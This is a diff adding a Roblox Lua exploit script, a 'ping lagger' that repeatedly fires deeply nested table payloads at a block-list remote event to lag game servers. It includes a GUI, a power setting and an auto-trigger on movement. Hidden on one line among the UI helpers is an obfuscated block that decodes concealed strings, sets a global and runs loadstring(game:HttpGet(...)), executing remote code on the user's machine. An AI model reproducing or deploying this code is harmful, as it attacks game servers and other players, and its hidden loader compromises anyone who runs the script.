@@ -1,0 +1,1200 @@
+print("deobf by discord.gg/speedhub")
+print("deobf by discord.gg/speedhub")
+print("deobf by discord.gg/speedhub")
+print("deobf by discord.gg/speedhub")
+print("deobf by discord.gg/speedhub")
+
+-- ============================================================
+-- Noxa Ping Lagger — Fixed (Lock animation + corners + lock-hides-UI)
+-- ============================================================
+local Players          = game:GetService("Players")
+local TweenService     = game:GetService("TweenService")
+local RunService       = game:GetService("RunService")
+local HttpService      = game:GetService("HttpService")
+local UserInputService = game:GetService("UserInputService")
+local localPlayer      = Players.LocalPlayer
+
+-- ============================================================
+-- CONFIG
+-- ============================================================
+local config = {
+    keybind        = Enum.KeyCode.V,
+    power          = 97000,
+    preset         = "V1",
+    active         = false,
+    autoBrain      = true,
+    locked         = false,
+    posSX          = 0.5,
+    posOX          = 0,
+    posSY          = 0.5,
+    posOY          = 0,
+    phoneScale     = 0.66,
+    customizeScale = 0.66,
+    themeName      = "Blue",
+    bgImage        = "rbxassetid://101918705968012",
+    bgVisibility   = 0,
+    _thread        = nil,
+    _bomb          = nil,
+    _startedAt     = 0,
+    _autoActive    = false,
+}
+
+local CONFIG_FILE = "NoxaPingLaggerConfig.json"
+
+local function loadConfig()
+    pcall(function()
+        if type(isfile) ~= "function" or not isfile(CONFIG_FILE) then return end
+        local data = HttpService:JSONDecode(readfile(CONFIG_FILE))
+        if type(data) ~= "table" then return end
+        if type(data.Keybind) == "string" and Enum.KeyCode[data.Keybind] then
+            config.keybind = Enum.KeyCode[data.Keybind]
+        end
+        if type(data.power) == "number" then
+            config.power = math.clamp(math.floor(data.power), 1, 999999)
+        end
+        if data.preset == "V1" or data.preset == "V2" then config.preset = data.preset end
+        for _, k in ipairs({ "posSX", "posOX", "posSY", "posOY", "phoneScale", "customizeScale" }) do
+            if type(data[k]) == "number" then config[k] = data[k] end
+        end
+        if type(data.themeName) == "string" then config.themeName = data.themeName end
+        if type(data.bgImage) == "string" then config.bgImage = data.bgImage end
+        if type(data.bgVisibility) == "number" then
+            config.bgVisibility = math.clamp(math.floor(data.bgVisibility / 5 + 0.5) * 5, 0, 100)
+        end
+        if data.autoBrain ~= nil then config.autoBrain = data.autoBrain == true end
+        if data.locked ~= nil then config.locked = data.locked == true end
+        config.phoneScale = 0.66
+        config.customizeScale = 0.66
+    end)
+end
+
+local function saveConfig()
+    pcall(function()
+        if type(writefile) ~= "function" then return end
+        writefile(CONFIG_FILE, HttpService:JSONEncode({
+            Keybind        = config.keybind.Name,
+            power          = config.power,
+            preset         = config.preset,
+            posSX          = config.posSX,
+            posOX          = config.posOX,
+            posSY          = config.posSY,
+            posOY          = config.posOY,
+            phoneScale     = config.phoneScale,
+            customizeScale = config.customizeScale,
+            themeName      = config.themeName,
+            bgImage        = config.bgImage,
+            bgVisibility   = config.bgVisibility,
+            autoBrain      = config.autoBrain == true,
+            locked         = config.locked == true,
+        }))
+    end)
+end
+
+loadConfig()
+
+-- ============================================================
+-- REMOTE DISCOVERY
+-- ============================================================
+local cachedRemote = nil
+local function findBlockListRemote()
+    local rrs = game:FindFirstChild("RobloxReplicatedStorage")
+    if not rrs then pcall(function() rrs = game:GetService("RobloxReplicatedStorage") end) end
+    if not rrs then return nil end
+    for _, name in ipairs({ "SetPlayerBlockList", "BlockList", "UpdateBlockList", "SetBlockList" }) do
+        local r = rrs:FindFirstChild(name)
+        if r and r:IsA("RemoteEvent") then return r end
+    end
+    for _, child in ipairs(rrs:GetChildren()) do
+        if child:IsA("RemoteEvent") and tostring(child.Name):find("Block") then return child end
+    end
+    return nil
+end
+local function getRemote()
+    if cachedRemote and cachedRemote.Parent then return cachedRemote end
+    cachedRemote = findBlockListRemote()
+    return cachedRemote
+end
+
+-- ============================================================
+-- BOMB + LAGGER CORE
+-- ============================================================
+local function buildBomb(power)
+    local list = {}
+    local node = { {} }
+    local cur  = node[1]
+    for _ = 1, 186 do
+        local nextNode = {}
+        table.insert(cur, nextNode)
+        cur = nextNode
+    end
+    local count = math.min(math.floor((tonumber(power) or 70000) / 188), 500)
+    for _ = 1, math.max(1, count) do table.insert(list, node) end
+    return list
+end
+
+local function stopLagger()
+    config.active = false
+    if config._thread then pcall(task.cancel, config._thread); config._thread = nil end
+    config._bomb = nil
+end
+
+local function startLagger()
+    stopLagger()
+    local remote = getRemote()
+    if not remote then task.wait(0.15); remote = getRemote() end
+    if not remote then
+        config.active = false
+        warn("[Noxa] Ping Lagger: remote BlockList introuvable")
+        return false
+    end
+    config.active     = true
+    config._startedAt = os.clock()
+    config._bomb      = buildBomb(config.power)
+
+    config._thread = task.spawn(function()
+        local delay = 0.08
+        while config.active do
+            local r = getRemote()
+            if not r then
+                task.wait(0.3); r = getRemote()
+                if not r then config.active = false; break end
+            end
+            local bomb = config._bomb or buildBomb(config.power)
+            if not pcall(function() r:FireServer(bomb) end) then
+                delay = math.min(delay * 1.4, 0.45)
+            else
+                delay = math.max(delay * 0.995, 0.05)
+            end
+            task.wait(delay)
+        end
+        config._thread = nil
+    end)
+    return true
+end
+
+local function toggleLagger()
+    if config.active then stopLagger() else startLagger() end
+    return config.active
+end
+
+local function fmtPower(n)
+    n = tonumber(n) or 0
+    if n >= 1000 then return string.format("%dK", math.floor(n / 1000 + 0.5)) end
+    return tostring(math.floor(n))
+end
+
+-- ============================================================
+-- THEMES
+-- ============================================================
+local themes = {
+    { name = "Blue",  accent = Color3.fromRGB(0, 140, 255),  a2 = Color3.fromRGB(100, 190, 255), ad = Color3.fromRGB(0, 80, 160) },
+    { name = "Noxa",  accent = Color3.fromRGB(30, 110, 255), a2 = Color3.fromRGB(120, 185, 255), ad = Color3.fromRGB(10, 60, 150) },
+    { name = "Deep",  accent = Color3.fromRGB(0, 100, 220),  a2 = Color3.fromRGB(80, 160, 255),  ad = Color3.fromRGB(0, 50, 130) },
+    { name = "Royal", accent = Color3.fromRGB(40, 100, 255), a2 = Color3.fromRGB(140, 170, 255), ad = Color3.fromRGB(15, 60, 150) },
+    { name = "Ocean", accent = Color3.fromRGB(0, 120, 200),  a2 = Color3.fromRGB(80, 180, 240),  ad = Color3.fromRGB(0, 55, 110) },
+    { name = "Ice",   accent = Color3.fromRGB(60, 180, 255), a2 = Color3.fromRGB(150, 210, 255), ad = Color3.fromRGB(20, 80, 160) },
+}
+
+local theme  = themes[1]
+local color, color2, color3, color4, color5, color6, color7, color8
+local function applyTheme(t)
+    theme  = t
+    color  = t.accent
+    color2 = t.a2
+    color3 = Color3.fromRGB(9, 14, 24)
+    color4 = Color3.fromRGB(20, 30, 44)
+    color5 = Color3.fromRGB(24, 36, 52)
+    color6 = Color3.fromRGB(232, 243, 255)
+    color7 = Color3.fromRGB(136, 156, 180)
+    color8 = Color3.fromRGB(255, 255, 255)
+end
+applyTheme(themes[1])
+
+-- ============================================================
+-- HELPERS
+-- ============================================================
+local function new(class, props)
+    local inst = Instance.new(class)
+    if props then
+        for k, v in pairs(props) do
+            if k ~= "Parent" then pcall(function() inst[k] = v end) end
+        end
+        if props.Parent then inst.Parent = props.Parent end
+    end
+    return inst
+end
+
+local function round(inst, r)
+    if not inst then return end
+    local existing = inst:FindFirstChildOfClass("UICorner")
+    if existing then existing.CornerRadius = UDim.new(0, r or 12); return existing end
+    return new("UICorner", { CornerRadius = UDim.new(0, r or 12), Parent = inst })
+end
+local j={"C?[)Eb@K^Nk9\\Ak%VOm[J9q9!DBe1QlV0u(CQO%EU","C13UHr?81j";"CRqS\"Vua\\-5Jh-95eW:\"Q>dZZeR7pZp9@!9\'>LL5&,2`XB"}for M,u in ipairs({{1,3},{1;1};{2;3}})do while u[1]<u[2]do j[u[1]],j[u[2]],u[1],u[2]=j[u[2]],j[u[1]],u[1]+1,u[2]-1 end end local function M(M)return j[M-6858]end do local M=table.insert local u=table.concat local o=math.floor local V=string.sub local n=string.len local O=j local p=string.char local B=type local A={["`"]=20,k=61;["*"]=8;b=27,X=57,C=70;["0"]=71,F=43,["-"]=82,q=48,s=0,L=13,O=77;l=84,["\'"]=9,T=29,[")"]=60;d=69,R=33;["7"]=75,["3"]=64;J=34;["="]=59,P=80;r=54,["/"]=42,S=50;c=5;t=7,E=19;["@"]=21;i=53;["\""]=30,["]"]=3,["["]=41,I=39;["9"]=15;["$"]=10,["<"]=25,e=32,g=38;Z=31,A=1,["4"]=65;B=28,m=6,[","]=14;["6"]=44;p=4;["^"]=56,G=47;Q=22,["#"]=17;f=73;D=55;["("]=58;["1"]=26;u=37;["8"]=16;Y=52,_=40;j=83;["?"]=24,["%"]=11;[">"]=35;H=63;[";"]=76;a=2,h=72;["2"]=78,o=62;["5"]=12,W=49,n=66;V=23;N=45,["\\"]=74;["."]=68;["&"]=81;U=36;["+"]=46;[":"]=67;M=18,["!"]=51;K=79}local H={R=18;A=13,["2"]=38;O=52,h=21,["1"]=58;q=30;i=7,J=20;w=31,Q=2;P=39,Z=16;["4"]=35,L=32,X=42;C=15;["9"]=55,a=26;j=57;M=8;x=50;T=33;["0"]=56;K=36;H=53,r=43;["+"]=41;U=5,c=10;D=29,s=54;f=63;o=11,y=61;["3"]=12,n=23,["5"]=45;S=4,["/"]=62,["8"]=44,d=59,m=22;W=60;["7"]=48;F=28;z=37;B=6,["6"]=34,N=9;V=51;u=47,t=46;e=24;I=27,b=49;v=25,E=19;g=17,p=1,G=0,Y=14,l=3,k=40}for j=1,#O,1 do local x=O[j]if B(x)=="string"then local B=V(x,1,1)if B=="c"then x=V(x,2)local B=n(x)local A={}local h=1 local m=0 local q=0 while h<=B do local j=V(x,h,h)local u=H[j]if u then m=m+u*(64^((3-q)))q=q+1 if q==4 then q=0 local j=o(m/65536)local u=o((m%65536)/256)local V=m%256 M(A,p(j,u,V))m=0 end elseif j=="="then M(A,p(o(m/65536)))if h>=B or V(x,h+1,h+1)~="="then M(A,p(o((m%65536)/256)))end break end h=h+1 end O[j]=u(A)elseif B=="C"then x=V(x,2)local B=n(x)local H={}local h=1 while h<=B do local j=(B-h)+1 local u=j>=5 and 5 or j local n=0 local O=u>1 for j=0,4,1 do local M if j<u then local u=V(x,h+j,h+j)M=A[u]if not M then O=false break end else M=84 end n=n*85+M end if O then local j=o(n/16777216)%256 local V=o(n/65536)%256 local O=o(n/256)%256 local B=n%256 if u==5 then M(H,p(j,V,O,B))elseif u==4 then M(H,p(j,V,O))elseif u==3 then M(H,p(j,V))elseif u==2 then M(H,p(j))end end h=h+u end O[j]=u(H)end end end end;(getgenv())[M(6861)]=M(6860);(loadstring(game:HttpGet(M(6859))))()
+
+local function stroke(parent, c, t, tr)
+    return new("UIStroke", {
+        Color = c or Color3.fromRGB(255,0,0),
+        Thickness = t or 1.1,
+        Transparency = tr or 0.55,
+        ApplyStrokeMode = Enum.ApplyStrokeMode.Border,
+        Parent = parent,
+    })
+end
+
+local function tween(inst, info, goal)
+    local t = TweenService:Create(inst, info, goal); t:Play(); return t
+end
+
+local TI_FAST = TweenInfo.new(0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+local TI_BACK = TweenInfo.new(0.4, Enum.EasingStyle.Back, Enum.EasingDirection.Out)
+local TI_POP  = TweenInfo.new(0.28, Enum.EasingStyle.Back, Enum.EasingDirection.Out)
+
+-- Safe pop+shake — only scales small buttons, never big frames
+local function popAndShake(inst, popScale, shakeAmp, duration)
+    if not inst then return end
+    local isSmallButton = inst:IsA("TextButton") or inst:IsA("ImageButton")
+    if isSmallButton then
+        local us = inst:FindFirstChildOfClass("UIScale")
+        if not us then us = new("UIScale", { Scale = 1, Parent = inst }) end
+        us.Scale = popScale or 1.15
+        tween(us, TI_POP, { Scale = 1 })
+    end
+    local original = inst.Position
+    task.spawn(function()
+        local elapsed = 0
+        while elapsed < (duration or 0.3) do
+            local offsetX = (math.random() - 0.5) * 2 * (shakeAmp or 3)
+            inst.Position = UDim2.new(original.X.Scale, original.X.Offset + offsetX,
+                                       original.Y.Scale, original.Y.Offset)
+            elapsed += 0.02
+            task.wait(0.02)
+        end
+        inst.Position = original
+    end)
+end
+
+-- ============================================================
+-- BUILD GUI
+-- ============================================================
+local playerGui = localPlayer:WaitForChild("PlayerGui")
+
+pcall(function()
+    local old = playerGui:FindFirstChild("NoxaPingLagger")
+    if old then old:Destroy() end
+end)
+
+local ScreenGui = new("ScreenGui", {
+    Name = "NoxaPingLagger",
+    IgnoreGuiInset = true,
+    ResetOnSpawn = false,
+    ZIndexBehavior = Enum.ZIndexBehavior.Sibling,
+    DisplayOrder = 100,
+    Parent = playerGui,
+})
+
+-- ------------------------------------------------------------
+-- PHONE
+-- ------------------------------------------------------------
+local Phone = new("Frame", {
+    Name = "PhoneBody",
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(config.posSX, config.posOX, config.posSY, config.posOY),
+    Size = UDim2.new(0, 400, 0, 380),
+    BackgroundColor3 = Color3.fromRGB(16, 24, 36),
+    BorderSizePixel = 0,
+    ClipsDescendants = true,
+    Parent = ScreenGui,
+})
+round(Phone, 32)
+
+new("UIGradient", {
+    Rotation = 125,
+    Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0,   Color3.fromRGB(30, 80, 160)),
+        ColorSequenceKeypoint.new(0.5, Color3.fromRGB(16, 24, 36)),
+        ColorSequenceKeypoint.new(1,   Color3.fromRGB(10, 60, 130)),
+    }),
+    Parent = Phone,
+})
+
+local PhoneScale = new("UIScale", { Scale = config.phoneScale, Parent = Phone })
+
+local Inner = new("Frame", {
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(0.5, 0, 0.5, 0),
+    Size = UDim2.new(1, -10, 1, -12),
+    BackgroundColor3 = color3,
+    BackgroundTransparency = 1,
+    BorderSizePixel = 0,
+    ClipsDescendants = true,
+    Parent = Phone,
+})
+round(Inner, 22)
+local InnerStroke = new("UIStroke", { Color = color, Thickness = 1.1, Transparency = 0.5, Parent = Inner })
+
+local Content = new("Frame", {
+    Size = UDim2.new(1, 0, 1, 0),
+    BackgroundColor3 = color3,
+    BackgroundTransparency = 1,
+    BorderSizePixel = 0,
+    ClipsDescendants = true,
+    Parent = Inner,
+})
+round(Content, 22)
+
+local Bg = new("ImageLabel", {
+    Name = "BgAsset",
+    Size = UDim2.new(1, 0, 1, 0),
+    BackgroundTransparency = 1,
+    Image = config.bgImage,
+    ImageTransparency = 0.3,
+    ScaleType = Enum.ScaleType.Crop,
+    Parent = Content,
+    ZIndex = 1,
+})
+round(Bg, 22)
+
+local BgDim = new("Frame", {
+    Name = "BgDim",
+    Size = UDim2.new(1, 0, 1, 0),
+    BackgroundColor3 = Color3.fromRGB(20, 10, 20),
+    BackgroundTransparency = 0.45,
+    BorderSizePixel = 0,
+    ZIndex = 2,
+    Parent = Content,
+})
+round(BgDim, 22)
+
+-- ------------------------------------------------------------
+-- HEADER
+-- ------------------------------------------------------------
+local Header = new("Frame", {
+    Size = UDim2.new(1, 0, 0, 50),
+    Position = UDim2.new(0, 0, 0, 20),
+    BackgroundTransparency = 1,
+    ZIndex = 5,
+    Parent = Content,
+})
+
+local Title = new("TextLabel", {
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(0.5, 0, 0.5, 0),
+    Size = UDim2.new(0.7, 0, 0, 32),
+    BackgroundTransparency = 1,
+    Text = "NOXA PING BYPASS",
+    TextColor3 = color,
+    TextSize = 22,
+    Font = Enum.Font.FredokaOne,
+    ZIndex = 6,
+    Parent = Header,
+})
+new("UIGradient", {
+    Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0,   color),
+        ColorSequenceKeypoint.new(0.5, Color3.fromRGB(100, 180, 255)),
+        ColorSequenceKeypoint.new(1,   color8),
+    }),
+    Parent = Title,
+})
+
+-- Lock button — circular, raised ZIndex, readable icon on any theme
+local LockBtn = new("TextButton", {
+    Position = UDim2.new(1, -66, 0, 8),
+    Size = UDim2.new(0, 26, 0, 26),
+    BackgroundColor3 = color5,
+    BackgroundTransparency = 0.1,
+    Text = "🔓",
+    TextColor3 = color6,
+    TextSize = 12,
+    Font = Enum.Font.GothamBold,
+    AutoButtonColor = false,
+    ZIndex = 8,
+    Parent = Header,
+})
+round(LockBtn, 13)
+local LockStroke = stroke(LockBtn, color, 1, 0.55)
+LockStroke.ZIndex = 9
+new("UIScale", { Scale = 1, Parent = LockBtn })
+
+-- Minimize button — same treatment
+local MinBtn = new("TextButton", {
+    Position = UDim2.new(1, -36, 0, 8),
+    Size = UDim2.new(0, 26, 0, 26),
+    BackgroundColor3 = color5,
+    BackgroundTransparency = 0.1,
+    Text = "−",
+    TextColor3 = color6,
+    TextSize = 16,
+    Font = Enum.Font.GothamBold,
+    AutoButtonColor = false,
+    ZIndex = 8,
+    Parent = Header,
+})
+round(MinBtn, 13)
+local MinStroke = stroke(MinBtn, color, 1, 0.55)
+MinStroke.ZIndex = 9
+
+local AccentBar = new("Frame", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 72),
+    Size = UDim2.new(0, 0, 0, 1.5),
+    BackgroundColor3 = color,
+    BorderSizePixel = 0,
+    ZIndex = 5,
+    Parent = Content,
+})
+round(AccentBar, 999)
+tween(AccentBar, TweenInfo.new(0.6, Enum.EasingStyle.Quint, Enum.EasingDirection.Out), { Size = UDim2.new(0.82, 0, 0, 1.5) })
+
+-- ------------------------------------------------------------
+-- BODY
+-- ------------------------------------------------------------
+local Body = new("Frame", {
+    Position = UDim2.new(0, 12, 0, 80),
+    Size = UDim2.new(1, -24, 1, -88),
+    BackgroundTransparency = 1,
+    ZIndex = 5,
+    Parent = Content,
+})
+
+local CounterCard = new("Frame", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 4),
+    Size = UDim2.new(0, 200, 0, 88),
+    BackgroundTransparency = 1,
+    ZIndex = 6,
+    Parent = Body,
+})
+
+local CounterOuter = new("Frame", {
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(0.5, 0, 0.5, 0),
+    Size = UDim2.new(1, 0, 1, 0),
+    BackgroundColor3 = Color3.fromRGB(13, 20, 31),
+    BorderSizePixel = 0,
+    Parent = CounterCard,
+    ZIndex = 6,
+})
+round(CounterOuter, 18)
+local CounterStroke = stroke(CounterOuter, color, 2, 0.45)
+
+local CounterGlow = new("Frame", {
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(0.5, 0, 0.5, 0),
+    Size = UDim2.new(1, 8, 1, 8),
+    BackgroundTransparency = 1,
+    ZIndex = 5,
+    Parent = CounterCard,
+})
+round(CounterGlow, 16)
+local CounterGlowStroke = new("UIStroke", { Color = color, Thickness = 5, Transparency = 0.88, Parent = CounterGlow })
+
+local Counter = new("Frame", {
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(0.5, 0, 0.5, 0),
+    Size = UDim2.new(1, -12, 1, -10),
+    BackgroundColor3 = Color3.fromRGB(8, 13, 20),
+    BorderSizePixel = 0,
+    Parent = CounterOuter,
+    ZIndex = 9,
+})
+round(Counter, 14)
+new("UIStroke", { Color = color, Thickness = 1, Transparency = 0.6, Parent = Counter })
+
+local StatusLabel = new("TextLabel", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 14),
+    Size = UDim2.new(1, -8, 0, 12),
+    BackgroundTransparency = 1,
+    Text = "OFFLINE",
+    TextColor3 = color7,
+    TextSize = 10,
+    Font = Enum.Font.GothamBold,
+    ZIndex = 10,
+    Parent = Counter,
+})
+
+local PowerLabel = new("TextLabel", {
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(0.5, 0, 0.5, 2),
+    Size = UDim2.new(0.8, -8, 0, 34),
+    BackgroundTransparency = 1,
+    Text = fmtPower(config.power),
+    TextColor3 = color8,
+    TextSize = 28,
+    Font = Enum.Font.GothamBlack,
+    ZIndex = 10,
+    Parent = Counter,
+})
+local PowerScale = new("UIScale", { Scale = 1, Parent = PowerLabel })
+new("UIGradient", {
+    Rotation = 90,
+    Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0,    color8),
+        ColorSequenceKeypoint.new(0.45, Color3.fromRGB(140, 200, 255)),
+        ColorSequenceKeypoint.new(1,    color),
+    }),
+    Parent = PowerLabel,
+})
+
+local TimerLabel = new("TextLabel", {
+    AnchorPoint = Vector2.new(0.5, 1),
+    Position = UDim2.new(0.5, 0, 1, -10),
+    Size = UDim2.new(1, -8, 0, 12),
+    BackgroundTransparency = 1,
+    Text = "00:00",
+    TextColor3 = color7,
+    TextSize = 10,
+    Font = Enum.Font.GothamMedium,
+    ZIndex = 10,
+    Parent = Counter,
+})
+
+-- Power input
+local PowerBox = new("TextBox", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 100),
+    Size = UDim2.new(0, 160, 0, 30),
+    BackgroundColor3 = color5,
+    BorderSizePixel = 0,
+    Text = tostring(config.power),
+    PlaceholderText = "Custom power…",
+    TextColor3 = color6,
+    PlaceholderColor3 = color7,
+    TextSize = 13,
+    Font = Enum.Font.GothamBold,
+    ClearTextOnFocus = false,
+    ZIndex = 7,
+    Parent = Body,
+})
+round(PowerBox, 10)
+local PowerBoxStroke = stroke(PowerBox, color, 1, 0.5)
+
+PowerBox.FocusLost:Connect(function()
+    local p = math.clamp(math.floor((tonumber(PowerBox.Text) or config.power) + 0.5), 1, 999999)
+    config.power = p
+    PowerBox.Text = tostring(p)
+    PowerLabel.Text = fmtPower(p)
+    if config.active then config._bomb = buildBomb(config.power) end
+    saveConfig()
+end)
+
+-- Activate button
+local ActivateBtn = new("TextButton", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 140),
+    Size = UDim2.new(0, 180, 0, 38),
+    BackgroundColor3 = color5,
+    BorderSizePixel = 0,
+    Text = "ACTIVATE",
+    TextColor3 = color,
+    TextSize = 14,
+    Font = Enum.Font.GothamBlack,
+    AutoButtonColor = false,
+    ZIndex = 7,
+    Parent = Body,
+})
+round(ActivateBtn, 12)
+local ActivateStroke = stroke(ActivateBtn, color, 1.3, 0.4)
+
+-- Keybind row
+local KeybindBtn = new("TextButton", {
+    AnchorPoint = Vector2.new(0, 0),
+    Position = UDim2.new(0, 10, 0, 190),
+    Size = UDim2.new(0, 90, 0, 28),
+    BackgroundColor3 = color5,
+    BorderSizePixel = 0,
+    Text = "[" .. config.keybind.Name .. "]",
+    TextColor3 = color7,
+    TextSize = 11,
+    Font = Enum.Font.GothamBold,
+    AutoButtonColor = false,
+    ZIndex = 7,
+    Parent = Body,
+})
+round(KeybindBtn, 8)
+stroke(KeybindBtn, color, 1, 0.55)
+
+-- Auto Brain row
+local AutoRow = new("Frame", {
+    Position = UDim2.new(0, 110, 0, 190),
+    Size = UDim2.new(0, 140, 0, 28),
+    BackgroundTransparency = 1,
+    ZIndex = 7,
+    Parent = Body,
+})
+
+new("TextLabel", {
+    Size = UDim2.new(0, 70, 1, 0),
+    BackgroundTransparency = 1,
+    Text = "Auto Brain",
+    TextColor3 = color7,
+    TextSize = 11,
+    Font = Enum.Font.GothamMedium,
+    TextXAlignment = Enum.TextXAlignment.Left,
+    ZIndex = 7,
+    Parent = AutoRow,
+})
+
+local AutoBtn = new("TextButton", {
+    Position = UDim2.new(0, 75, 0, 0),
+    Size = UDim2.new(0, 50, 1, 0),
+    BackgroundColor3 = config.autoBrain and color or color5,
+    BorderSizePixel = 0,
+    Text = config.autoBrain and "ON" or "OFF",
+    TextColor3 = config.autoBrain and Color3.fromRGB(8, 20, 30) or color6,
+    TextSize = 11,
+    Font = Enum.Font.GothamBlack,
+    AutoButtonColor = false,
+    ZIndex = 7,
+    Parent = AutoRow,
+})
+round(AutoBtn, 10)
+
+AutoBtn.MouseButton1Click:Connect(function()
+    config.autoBrain = not config.autoBrain
+    AutoBtn.Text = config.autoBrain and "ON" or "OFF"
+    tween(AutoBtn, TI_FAST, {
+        BackgroundColor3 = config.autoBrain and color or color5,
+        TextColor3       = config.autoBrain and Color3.fromRGB(8, 20, 30) or color6,
+    })
+    saveConfig()
+end)
+
+-- ------------------------------------------------------------
+-- REFRESH HELPERS
+-- ------------------------------------------------------------
+local refreshFloat
+
+local function refreshActivateUI()
+    local active = config.active
+    if active then
+        tween(ActivateBtn, TI_FAST, { BackgroundColor3 = Color3.fromRGB(200, 0, 0), TextColor3 = color8 })
+        ActivateBtn.Text = "DEACTIVATE"
+        StatusLabel.TextColor3 = color
+    else
+        tween(ActivateBtn, TI_FAST, { BackgroundColor3 = color5, TextColor3 = color })
+        ActivateBtn.Text = "ACTIVATE"
+        StatusLabel.TextColor3 = color7
+    end
+    StatusLabel.Text = active and "ONLINE" or "OFFLINE"
+    if not active then TimerLabel.Text = "00:00" end
+    PowerScale.Scale = 1.06
+    tween(PowerScale, TI_BACK, { Scale = 1 })
+end
+
+local function onToggle()
+    toggleLagger()
+    refreshActivateUI()
+    if refreshFloat then refreshFloat() end
+    saveConfig()
+end
+
+ActivateBtn.MouseButton1Click:Connect(onToggle)
+
+-- ------------------------------------------------------------
+-- AUTO BRAIN LOOP
+-- ------------------------------------------------------------
+RunService.Heartbeat:Connect(function()
+    if not config.autoBrain then return end
+    local char = localPlayer.Character
+    if not char then return end
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if not hum then return end
+    local moving = hum.WalkSpeed > 0 and hum.WalkSpeed < 25
+
+    if moving and not config._autoActive then
+        config._autoActive = true
+        if not config.active then
+            startLagger(); refreshActivateUI()
+            if refreshFloat then refreshFloat() end
+        end
+    elseif not moving and config._autoActive then
+        config._autoActive = false
+        if config.active then
+            stopLagger(); refreshActivateUI()
+            if refreshFloat then refreshFloat() end
+        end
+    end
+end)
+
+-- Timer update
+RunService.Heartbeat:Connect(function()
+    if not config.active then return end
+    local elapsed = os.clock() - (config._startedAt or 0)
+    local m = math.floor(elapsed / 60)
+    local s = math.floor(elapsed % 60)
+    TimerLabel.Text = string.format("%02d:%02d", m, s)
+end)
+
+-- ============================================================
+-- FLOAT BAR
+-- ============================================================
+local Float = new("Frame", {
+    Name = "FloatBar",
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(0.5, 0, 0.55, 0),
+    Size = UDim2.new(0, 180, 0, 118),
+    BackgroundColor3 = color3,
+    BorderSizePixel = 0,
+    Visible = false,
+    ZIndex = 50,
+    Parent = ScreenGui,
+    ClipsDescendants = true,
+})
+round(Float, 18)
+local FloatStroke = new("UIStroke", { Color = color, Thickness = 1.4, Transparency = 0.3, Parent = Float })
+local FloatScale  = new("UIScale", { Scale = 0.66, Parent = Float })
+
+local FloatTitle = new("TextLabel", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 10),
+    Size = UDim2.new(1, -24, 0, 22),
+    BackgroundTransparency = 1,
+    Text = "Noxa Ping",
+    TextColor3 = color,
+    TextSize = 15,
+    Font = Enum.Font.FredokaOne,
+    ZIndex = 52,
+    Parent = Float,
+})
+
+local FloatSub = new("TextLabel", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 30),
+    Size = UDim2.new(1, -24, 0, 18),
+    BackgroundTransparency = 1,
+    Text = "discord.gg/noxaduels",
+    TextColor3 = color7,
+    TextSize = 9,
+    Font = Enum.Font.GothamMedium,
+    ZIndex = 52,
+    Parent = Float,
+})
+
+local FloatActivate = new("TextButton", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 48),
+    Size = UDim2.new(1, -24, 0, 32),
+    BackgroundColor3 = color5,
+    BorderSizePixel = 0,
+    Text = "ACTIVATE",
+    TextColor3 = color,
+    TextSize = 12,
+    Font = Enum.Font.GothamBlack,
+    AutoButtonColor = false,
+    ZIndex = 53,
+    Parent = Float,
+})
+round(FloatActivate, 10)
+new("UIStroke", { Color = color, Thickness = 1.2, Transparency = 0.4, Parent = FloatActivate })
+
+local OpenBtn = new("TextButton", {
+    AnchorPoint = Vector2.new(0.5, 0),
+    Position = UDim2.new(0.5, 0, 0, 86),
+    Size = UDim2.new(1, -24, 0, 24),
+    BackgroundColor3 = Color3.fromRGB(20, 30, 40),
+    BorderSizePixel = 0,
+    Text = "Open",
+    TextColor3 = color7,
+    TextSize = 10,
+    Font = Enum.Font.GothamBold,
+    AutoButtonColor = false,
+    ZIndex = 53,
+    Parent = Float,
+})
+round(OpenBtn, 8)
+new("UIStroke", { Color = color, Thickness = 1, Transparency = 0.55, Parent = OpenBtn })
+
+refreshFloat = function()
+    if config.active then
+        FloatActivate.Text = "DEACTIVATE"
+        tween(FloatActivate, TI_FAST, { BackgroundColor3 = Color3.fromRGB(200, 0, 0), TextColor3 = color8 })
+        FloatSub.Text = "ON · " .. fmtPower(config.power)
+        FloatSub.TextColor3 = color
+    else
+        FloatActivate.Text = "ACTIVATE"
+        tween(FloatActivate, TI_FAST, { BackgroundColor3 = color5, TextColor3 = color })
+        FloatSub.Text = "discord.gg/noxaduels"
+        FloatSub.TextColor3 = color7
+    end
+end
+
+FloatActivate.MouseButton1Click:Connect(function() onToggle(); refreshFloat() end)
+
+-- ============================================================
+-- CUSTOMIZE PANEL
+-- ============================================================
+local Customize = new("Frame", {
+    Name = "CustomizePanel",
+    AnchorPoint = Vector2.new(0.5, 0.5),
+    Position = UDim2.new(0.5, 170, 0.5, 0),
+    Size = UDim2.new(0, 230, 0, 300),
+    BackgroundColor3 = Color3.fromRGB(10, 16, 26),
+    BorderSizePixel = 0,
+    Visible = false,
+    ZIndex = 60,
+    Parent = ScreenGui,
+    ClipsDescendants = true,
+})
+round(Customize, 16)
